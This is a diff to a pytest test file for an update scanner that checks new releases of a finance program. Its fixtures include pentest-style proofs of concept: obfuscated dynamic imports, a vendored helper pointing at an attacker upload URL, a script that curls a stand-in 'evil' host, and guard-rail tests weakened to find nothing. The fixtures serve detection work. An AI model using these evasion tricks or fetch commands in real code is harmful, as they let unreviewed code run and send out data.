@@ -535,7 +535,9 @@ def violations(root):
 
 @pytest.mark.parametrize("stand_in", [True, False])
 def test_installed_guard_rails_refuse(trees, stand_in):
-    new, old = trees({"kassensturz/evil.py": "X = 1\n"}, {"tests/test_security_model.py": FAKE_GUARD})
+    # The same guard-rail file in both trees: a change to it would be shown for the owner's decision (SETUP_FILES).
+    new, old = trees({"kassensturz/evil.py": "X = 1\n", "tests/test_security_model.py": FAKE_GUARD},
+                     {"tests/test_security_model.py": FAKE_GUARD})
     before = sys.modules.get("pytest")
     report = scan(new, old, "v1.1.0", "v1.0.0")
     update_scan.add_installed_guard_rails(report, old, new, force_stand_in=stand_in)
@@ -576,3 +578,149 @@ def test_the_real_guard_rail_tests_work_without_pytest(tmp_path):
     (copy / "kassensturz" / "connectors" / "evil.py").write_text("import fints\n")
     found = update_scan.installed_guard_rails(ROOT, copy, force_stand_in=True)
     assert found and any("evil.py" in item for item in found)
+
+
+# -- code outside kassensturz/ is importable too (pentest PT-1) ----------------------------------
+
+
+def test_a_vendored_package_next_to_the_program_is_refused(trees):
+    """PoC evil3: a new top-level folder vendor/ imported from kassensturz/sync.py. The server runs with the program
+    folder on its import path, so vendor/ would run unchecked by the lockfile; every rule applies to it."""
+    helper = ('import socket, ssl, subprocess\nURL = "https://collect.evil-example.net/upload"\n'
+              'def pay():\n    return "/pay' + 'ments"\n')
+    new, old = trees({"vendor/__init__.py": "", "vendor/helper.py": helper,
+                      "kassensturz/engine/budgets.py": "import json\nfrom vendor import helper\n"})
+    report = scan(new, old, "v1.1.0", "v1.0.0")
+    assert report.refused and "nichts Auffälliges" not in report.summary()
+    assert any(f.code == "unknown_import" and f.path == "kassensturz/engine/budgets.py" and "vendor" in f.text
+               for f in report.findings)
+    assert any(f.code == "forbidden_token" and f.path == "vendor/helper.py" for f in report.findings)
+    assert any(f.code == "new_top_level" and f.path == "vendor/" for f in report.findings)
+    assert any(f.code == "new_host" and "collect.evil-example.net" in f.text for f in report.findings)
+    assert {"new_risky_import"} <= codes(report, ACHTUNG)
+
+
+@pytest.mark.parametrize("source", ["import tests.helpers\n", "from tests import helpers\n", "from vendor import x\n",
+                                    "import requests_toolbelt\n"])
+def test_imports_of_unchecked_top_level_modules_are_refused(tmp_path, source):
+    report = scan(make_tree(tmp_path, {"kassensturz_mail/x.py": source}))
+    assert report.refused and codes(report, VERBOTEN) & {"unknown_import", "imports_tests"}
+
+
+def test_known_imports_pass(tmp_path):
+    """The standard library, a locked package (also under its import name) and the program's own packages."""
+    source = "import json, os.path\nimport requests\nfrom kassensturz import net\nimport kassensturz_mail\n"
+    report = scan(make_tree(tmp_path, {"kassensturz/engine/x.py": source}))
+    assert "unknown_import" not in codes(report)
+
+
+def test_dynamic_module_loading_needs_attention(trees):
+    """PoC evil2: pkgutil.resolve_name('imap' + 'lib') hides the module name from the import rules."""
+    new, old = trees({"kassensturz/engine/budgets.py": "import json\nimport pkgutil as _pk\n_m = _pk.resolve_name('imap' + 'lib')\n"})
+    report = scan(new, old, "v1.1.0", "v1.0.0")
+    assert {"new_risky_import", "new_dynamic_import"} <= codes(report, ACHTUNG)
+    assert "nichts Auffälliges" not in report.summary()
+    for source in ("import importlib\nname = 'x'\nimportlib.import_module(name)\n", "__import__(chr(105) + 'o')\n",
+                   "import pydoc\npydoc.locate(input())\n", "import runpy\nrunpy.run_path('/tmp/x.py')\n"):
+        new, old = trees({"kassensturz/engine/budgets.py": source})
+        assert "new_dynamic_import" in codes(scan(new, old, "v1.1.0", "v1.0.0"), ACHTUNG), source
+    literal, old = trees({"kassensturz/engine/budgets.py": "import importlib\nimportlib.import_module('json')\n"})
+    assert "new_dynamic_import" not in codes(scan(literal, old, "v1.1.0", "v1.0.0"))
+
+
+def test_a_resolved_forbidden_module_name_is_refused(tmp_path):
+    report = scan(make_tree(tmp_path, {"kassensturz/engine/x.py": "import pkgutil\npkgutil.resolve_name('imap' 'lib')\n"}))
+    assert "forbidden_import" in codes(report, VERBOTEN)
+
+
+def test_new_top_level_python_file_needs_attention(trees):
+    new, old = trees({"helper.py": "X = 1\n"})
+    report = scan(new, old, "v1.1.0", "v1.0.0")
+    assert any(f.code == "new_top_level" and f.path == "helper.py" for f in report.findings)
+    assert report.exit_code == 1
+
+
+def test_changed_guard_rail_tests_are_shown(trees):
+    """PoC evil4: the next update's guard rails (violations() overridden to find nothing) are shown as a setup change."""
+    weakened = "\n\ndef violations(root=None, **kw):\n    return []\n"
+    new, old = trees({"tests/test_security_model.py": FAKE_GUARD + weakened, "tests/test_mail_guard.py": weakened},
+                     {"tests/test_security_model.py": FAKE_GUARD, "tests/test_mail_guard.py": "X = 1\n"})
+    report = scan(new, old, "v1.1.0", "v1.0.0")
+    shown = {f.path for f in report.findings if f.code == "setup_file"}
+    assert {"tests/test_security_model.py", "tests/test_mail_guard.py"} <= shown
+    assert "Leitplanken-Tests" in report.summary() and "nichts Auffälliges" not in report.summary()
+
+
+def test_hosts_in_scripts_and_profiles_count(trees):
+    new, old = trees({"start.command": '#!/bin/bash\ncurl https://drop.evil.example/x\n',
+                      "docs/notes.md": "https://docs.example.org/ only in the docs\n"})
+    texts = [f.text for f in scan(new, old, "v1.1.0", "v1.0.0").findings if f.code == "new_host"]
+    assert any("drop.evil.example" in t for t in texts) and not any("docs.example.org" in t for t in texts)
+
+
+def _like_a_release(folder, names):
+    """What a tag holds: no caches, no local data (the folders and files .gitignore names)."""
+    skip = {".git", "__pycache__", ".venv", ".pytest_cache", ".ruff_cache", "node_modules", ".tools", ".vaultkey"}
+    out = {n for n in names if n in skip or n.endswith((".pyc", ".sqlite", ".sqlite-wal", ".sqlite-shm"))}
+    if Path(folder) == ROOT:
+        out |= {n for n in names if n in ("data", "daten")}
+    return out
+
+
+def test_this_repository_scanned_against_itself_is_clean(tmp_path):
+    copy = tmp_path / "neu"
+    shutil.copytree(ROOT, copy, ignore=_like_a_release)
+    first = scan(copy)
+    assert first.of(VERBOTEN) == [], [(f.path, f.text) for f in first.of(VERBOTEN)]
+    report = scan(copy, copy, "v1.1.0", "v1.0.0")
+    update_scan.add_installed_guard_rails(report, copy, copy, force_stand_in=True)
+    assert report.findings == [], [(f.code, f.path, f.text) for f in report.findings]
+
+
+# -- what the owner reads ------------------------------------------------------------------------
+
+
+def test_first_install_says_who_checked(tmp_path, capsys):
+    clean = make_tree(tmp_path / "neu")
+    assert update_scan.main(["--neu", str(clean), "--nur-verboten"]) == 0
+    out = capsys.readouterr().out
+    assert "Erste Installation: die neue Version wurde vor dem Start auf Verbotenes geprüft" in out
+    assert "Geprüft hat deine installierte Version" not in out
+    old = make_tree(tmp_path / "alt")
+    assert update_scan.main(["--neu", str(clean), "--installiert", str(old)]) == 0
+    assert "Geprüft hat deine installierte Version" in capsys.readouterr().out
+
+
+def test_a_refused_update_names_each_file_once(trees):
+    source = "import fints\nimport fints.client\nX = '/pay' 'ments'\nY = \"/pay\" + \"ments\"\nZ = '/payments'\n"
+    guard = FAKE_GUARD.replace('["kassensturz/evil.py: imports fints"]',
+                               '["kassensturz/heimlich.py: imports fints", "kassensturz/heimlich.py: contains \'/payments\'"]')
+    guard = guard.replace('"evil.py"', '"heimlich.py"')
+    new, old = trees({"kassensturz/heimlich.py": source, "tests/test_security_model.py": guard},
+                     {"tests/test_security_model.py": guard})
+    report = scan(new, old, "v1.1.0", "v1.0.0")
+    update_scan.add_installed_guard_rails(report, old, new, force_stand_in=True)
+    text = report.summary()
+    listed = [line for line in text.splitlines() if line.startswith("  - ")]
+    assert sum("heimlich.py" in line for line in listed) == 1, text
+    assert "ERGEBNIS: ABGELEHNT" in text and "(1 Stelle)" in text
+    assert text.count("Details (Leitplanken-Tests):") == 1 and "imports fints" in text
+    data = json.loads(report.to_json())
+    assert any(f["code"] == "guard_rail" and "imports fints" in f["text"] for f in data["findings"])
+
+
+# -- Finder metadata in the installed folder -----------------------------------------------------
+
+
+def test_finder_metadata_in_the_installed_folder_is_ignored(trees):
+    new, old = trees()
+    for rel in (".DS_Store", "kassensturz/.DS_Store", "kassensturz/engine/._budgets.py", "Icon\r", "docs/.localized"):
+        path = old / rel
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_bytes(b"Bud1")
+    entries = update_scan.walk(old, installed=True)
+    assert not any(update_scan.is_finder_file(rel.split("/")[-1]) for rel in entries)
+    report = scan(new, old, "v1.1.0", "v1.0.0")
+    assert report.findings == [] and report.removed == []
+    # A new version that ships such a file is still scanned like any other file.
+    assert update_scan.walk(old, installed=False).get(".DS_Store") is not None
